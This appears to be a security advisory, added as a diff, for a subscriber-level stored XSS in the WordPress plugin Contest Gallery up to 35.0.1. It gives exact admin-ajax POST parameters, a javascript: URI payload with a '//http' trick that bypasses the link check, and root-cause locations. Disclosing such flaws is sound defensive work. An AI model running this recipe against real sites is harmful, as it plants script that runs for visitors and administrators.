@@ -1,0 +1,47 @@
+# Contest Gallery <= 35.0.1 - Subscriber+ Stored XSS via Upload Field-Type Confusion
+
+## Description
+The upload handler stores form-field entries using client-supplied field type and ID without validation. An attacker stores `Field_Type='url-f'` for a text field. The gallery JS renderer wraps `url-f` content in `<a href="...">` checking only `indexOf("http")`. A `javascript:` URI with `http` in a `//` comment defeats the check.
+
+## Reproduction
+
+1. As Subscriber, open the upload page `[cg_users_upload id="1"]`. Extract `cg_nonce` (from `CG1LAction` localized object) and `check` (hidden input `id='cg_check'`).
+
+2. POST to `/wp-admin/admin-ajax.php`:
+```
+action=post_cg_gallery_form_upload
+cg_nonce=<nonce>
+check=<check_hash>
+GalleryID=1
+cg_upload_action=1
+data[0][]=<valid PNG>
+form_input[0][]=url                                    # claimed type (never validated)
+form_input[0][]=3                                      # field ID of admin's TEXT field
+form_input[0][]=2                                      # order
+form_input[0][]=javascript:opener.window.__cgxss=9//http  # payload
+```
+
+3. Entry is stored as `Field_Type='url-f'` and auto-activated (`ActivateUpload=1` default).
+
+4. As any visitor, open the gallery page `[cg_gallery id="1"]`, type in the search box (triggers JS re-render), then click the entry title. The payload executes in the site origin.
+
+## Payload
+```
+javascript:opener.window.__cgxss=9//http
+```
+The `//http` comment defeats `indexOf("http")` — without it, `http://` is prefixed and the payload is inert.
+
+## Root Cause
+- `users-upload-check.php:~1265` — `$ft = $value` from `$_POST['form_input']`, never validated against field definitions (registration flow DOES validate at `cg-user-functions.php:156-167`)
+- `cg-json-upload-form-info-data-files-new.php:136,175` — outputs `field-type`/`field-content` from DB with no `esc_url`
+- `cg_gallery.min.js` `setInfoGalleryDiv` — only checks `indexOf("http")` before wrapping in `<a href>`
+
+## Impact
+Stored XSS executing in site origin. Any visitor (including admin) who uses gallery search/sort/filter and clicks the entry title executes attacker JS. UI:R required.
+
+## CVSS 3.1
+5.2 (Medium) — AV:N/AC:L/PR:L/UI:R/S:C/C:L/I:L/A:N
+
+## References
+- https://wordpress.org/plugins/contest-gallery/
+- https://patchstack.com/database/Wordpress/Plugin/contest-gallery
